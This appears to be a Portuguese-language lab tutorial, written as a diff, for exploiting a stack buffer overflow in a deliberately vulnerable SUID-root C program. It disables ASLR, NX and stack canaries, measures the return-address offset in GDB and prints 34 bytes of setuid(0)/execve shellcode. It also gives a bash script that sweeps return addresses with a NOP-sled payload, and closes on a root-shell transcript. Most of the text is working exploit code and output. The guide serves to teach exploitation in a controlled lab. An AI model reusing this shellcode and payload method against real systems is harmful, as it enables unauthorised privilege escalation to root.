@@ -1,0 +1,268 @@
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+1. Criar usuário test:
+	sudo adduser test
+
+2. Entrar no usuário test
+	su - test
+
+3. Criar o arquivo vuln.c no usuário test
+	vim vuln.c
+
+#include <stdio.h>
+#include <string.h>
+#include <unistd.h>
+
+void func(char *name) {
+    char buf[100];
+    strcpy(buf, name);
+    printf("Welcome %s\n", buf);
+}
+
+int main(int argc, char *argv[]) {
+    func(argv[1]);
+    return 0;
+}
+
+4. Compilar desativando os mecanismos de proteção do SO
+
+	sudo gcc vuln.c -o vuln -fno-stack-protector -m32 -z execstack
+
+	Aqui vai dar erro, pois o usuário test não tem permissões de root.
+	Deve-se voltar para o usuário original e compilar de lá:
+
+		exit
+		sudo su
+		cd /home/test
+
+	Agora vai compilar:
+
+		gcc vuln.c -o vuln -fno-stack-protector -m32 -z execstack
+
+	Execute os comandos abaixo para tornar o binário SUID root:
+	(SUID = quando outro usuário executar, rodará com os privilégios do dono)
+
+		chown root:test vuln
+		chmod 550 vuln
+		chmod u+s vuln
+
+	Confirme com:
+		ls -la vuln
+		-> deve mostrar: -r-sr-x--- 1 root test
+
+	Saia do root e volte para o usuário test:
+		exit
+		su - test
+
+5. Desligar o ASLR (Address Space Layout Randomization)
+
+	ASLR aleatoriza os endereços de memória a cada execução, impossibilitando
+	apontar para o shellcode. Deve ser desligado para este exercício.
+
+		echo "0" | sudo dd of=/proc/sys/kernel/randomize_va_space
+
+	Confirme:
+		cat /proc/sys/kernel/randomize_va_space
+		-> deve retornar: 0
+
+	(Reative após o teste:
+		echo "2" | sudo dd of=/proc/sys/kernel/randomize_va_space
+	)
+
+6. Descobrir o offset até o EIP (endereço de retorno)
+
+	Abra o GDB:
+		gdb -q ./vuln
+
+	Coloque breakpoint na função vulnerável:
+		break func
+
+	Rode com 116 A's para observar a pilha:
+		run $(python3 -c 'print("A"*116)')
+
+	Inspecione onde buf foi alocado:
+		print $ebp
+		-> ex: $1 = (void *) 0xffffd4ac
+
+	O compilador aloca buf[100] com padding para alinhamento.
+	Use o comando info frame para ver o tamanho real do frame:
+		info frame
+		-> procure "Saved registers: ... eip at 0x..."
+
+	Ou use a técnica de padrão cíclico para medir o offset exato:
+		(gdb) run $(python3 -c 'print("A"*108 + "BBBB" + "CCCC")')
+		-> se EIP = 0x43434343 ("CCCC"), o offset é 112 bytes
+
+	RESULTADO NESTE TESTE: offset = 112 bytes
+	Ou seja, os primeiros 112 bytes preenchem buf + padding + EBP salvo.
+	Os bytes 113–116 sobrescrevem o EIP (endereço de retorno).
+
+7. Entender a diferença GDB vs bash (muito importante!)
+
+	O GDB injeta variáveis de ambiente extras (LINES, COLUMNS, TERM_PROGRAM, etc.)
+	que empurram a pilha para baixo. Isso faz com que os endereços de memória
+	vistos no GDB sejam diferentes dos endereços reais quando o binário roda
+	diretamente no bash.
+
+	Regra geral: fora do GDB, o buf fica em endereços MAIORES
+	(aproximadamente 0x60 a 0x80 bytes acima do valor visto no GDB).
+
+	Também o nome do executável muda:
+	- No GDB:   argv[0] = "/home/test/vuln"  (15 chars)
+	- No bash:  argv[0] = "./vuln"            (6 chars)
+	Essa diferença de 9 bytes também desloca a pilha.
+
+	Por isso, o endereço correto deve ser encontrado por tentativa e erro
+	no bash (ver passo 10).
+
+8. Confirmar proteções desabilitadas
+
+	Verifique com checksec (instale com: sudo apt install checksec):
+		checksec --file=./vuln
+
+	O resultado deve mostrar:
+		NX disabled   <- pilha executável (shellcode vai rodar)
+		No PIE        <- endereços fixos (não aleatorizados pelo binário)
+		No canary     <- sem proteção de stack smashing
+
+	NX desabilitado é essencial: com NX ativo, executar código na pilha
+	causaria falha imediata mesmo com o overflow funcionando.
+
+9. Criar o shellcode correto
+
+	PROBLEMA COM SHELLCODE INGÊNUO (bug de auto-sobrescrita):
+	─────────────────────────────────────────────────────────
+	Um shellcode simples de execve faz push de "/bin" e "//sh" na pilha.
+	Porém, ao iniciar o shellcode, ESP aponta logo ACIMA do shellcode na pilha.
+	Quando o shellcode executa os push's, ele grava SOBRE seus próprios bytes!
+
+	Exemplo do crash:
+		Shellcode em:  0xffffd470
+		ESP inicial:   0xffffd49c  (apenas 4 bytes acima do fim do shellcode)
+		push "/bin" grava em 0xffffd498 → sobrescreve bytes do shellcode
+		→ SIGSEGV
+
+	SOLUÇÃO: sub esp, 0x40
+	──────────────────────
+	Adicionar no início do shellcode:
+		sub esp, 0x40   ; move ESP 64 bytes para baixo, longe do shellcode
+	Isso garante que os push's subsequentes não atinjam a área do shellcode.
+	Instrução em bytes: \x83\xec\x40  (3 bytes)
+
+	PROBLEMA COM setuid E bash:
+	───────────────────────────
+	O binário é SUID root: quando executado pelo usuário "test", o euid=0 (root),
+	mas o ruid permanece como "test". O bash (/bin/sh) detecta essa diferença
+	(ruid ≠ euid) e DESCARTA o privilégio de root automaticamente.
+
+	Solução: chamar setuid(0) no início do shellcode para igualar ruid=euid=0.
+	Syscall 23 (0x17) no Linux x86 32-bit.
+
+	SHELLCODE FINAL (34 bytes):
+	───────────────────────────
+	Assembly:
+
+	; --- setuid(0) ---
+	xor eax, eax        ; zera eax
+	xor ebx, ebx        ; ebx = 0 (uid=0 = root)
+	mov al, 0x17        ; syscall 23 = setuid
+	int 0x80            ; setuid(0) → ruid=euid=0
+
+	; --- corrige ESP (evita auto-sobrescrita) ---
+	sub esp, 0x40       ; move stack pointer 64 bytes para baixo
+
+	; --- execve("/bin//sh", NULL, NULL) ---
+	xor eax, eax        ; zera eax novamente
+	push eax            ; NULL terminador
+	push 0x68732f2f     ; "//sh"
+	push 0x6e69622f     ; "/bin"
+	mov ebx, esp        ; ebx → "/bin//sh"
+	xor ecx, ecx        ; ecx = NULL (argv)
+	xor edx, edx        ; edx = NULL (envp)
+	mov al, 0x0b        ; syscall 11 = execve
+	int 0x80
+
+	Bytes (34 bytes):
+	\x31\xc0\x31\xdb\xb0\x17\xcd\x80\x83\xec\x40\x31\xc0\x50
+	\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9
+	\x31\xd2\xb0\x0b\xcd\x80
+
+	Verificação de tamanho:
+		setuid:      \x31\xc0\x31\xdb\xb0\x17\xcd\x80       =  8 bytes
+		sub esp:     \x83\xec\x40                             =  3 bytes
+		xor eax:     \x31\xc0                                 =  2 bytes
+		push NULL:   \x50                                      =  1 byte
+		push //sh:   \x68\x2f\x2f\x73\x68                    =  5 bytes
+		push /bin:   \x68\x2f\x62\x69\x6e                    =  5 bytes
+		mov ebx,esp: \x89\xe3                                 =  2 bytes
+		xor ecx:     \x31\xc9                                 =  2 bytes
+		xor edx:     \x31\xd2                                 =  2 bytes
+		mov al,0x0b: \xb0\x0b                                 =  2 bytes
+		int 0x80:    \xcd\x80                                 =  2 bytes
+		                                              TOTAL = 34 bytes
+
+10. Composição do payload e execução
+
+	Estrutura do payload (total = 116 bytes):
+	┌──────────────────────────────────────┬──────────────────┬─────────────────────┐
+	│  78 bytes — NOP sled (\x90)          │  34 bytes —      │  4 bytes —          │
+	│  (qualquer NOP dentro desta área     │  shellcode       │  endereço de        │
+	│   já executa o shellcode a seguir)   │  (34 bytes)      │  retorno (EIP)      │
+	└──────────────────────────────────────┴──────────────────┴─────────────────────┘
+	  78 + 34 = 112 bytes (preenche buf[100] + padding + EBP salvo)
+	  + 4 bytes de endereço = 116 bytes total
+
+	ATENÇÃO — sem bytes nulos no endereço:
+	strcpy() para ao encontrar \x00. Evite endereços como 0xffffd400
+	(o byte \x00 cortaria o payload antes de chegar ao EIP).
+	Prefira endereços onde todos os 4 bytes são não-nulos, ex: 0xffffd490.
+
+	ATENÇÃO — use sys.stdout.buffer.write em Python3:
+	print() e sys.stdout.write() tentam codificar como UTF-8, corrompendo
+	bytes do shellcode acima de \x7f. Use sempre o modo binário.
+
+	ESTRATÉGIA — varredura de endereços com script:
+	O NOP sled de 78 bytes dá uma tolerância de ±78 bytes no endereço de retorno.
+	Qualquer endereço que caia dentro do NOP sled já funcionará.
+	Use um loop para testar vários endereços candidatos:
+
+	vim /home/test/exploit.sh
+
+	#!/bin/bash
+	cd /home/test
+	for addr in 0xffffd490 0xffffd480 0xffffd498 0xffffd488 0xffffd4a0 \
+	            0xffffd470 0xffffd4b0 0xffffd460 0xffffd4c0
+	do
+	  echo "Trying: $addr"
+	  ./vuln $(python3 -c "
+	import sys, struct
+	addr = struct.pack('<I', $addr)
+	sys.stdout.buffer.write(
+	    b'\x90'*78 +
+	    b'\x31\xc0\x31\xdb\xb0\x17\xcd\x80\x83\xec\x40\x31\xc0\x50'
+	    b'\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9'
+	    b'\x31\xd2\xb0\x0b\xcd\x80' +
+	    addr
+	)")
+	done
+
+	chmod +x /home/test/exploit.sh
+	./exploit.sh
+	
+	./vuln $(python3 -c "import sys,struct;sys.stdout.buffer.write(b'\x90'*78+b'\x31\xc0\x31\xdb\xb0\x17\xcd\x80\x83\xec\x40\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xc9\x31\xd2\xb0\x0b\xcd\x80'+struct.pack('<I',0xffffd490))")
+
+
+	RESULTADO NESTE TESTE:
+	O endereço 0xffffd490 funcionou na primeira tentativa.
+	Saída do terminal:
+
+		Trying: 0xffffd490
+		Welcome [NOPs][shellcode][endereço]
+		# whoami
+		root
+		#
+
+	Shell root obtido com sucesso!
+
+
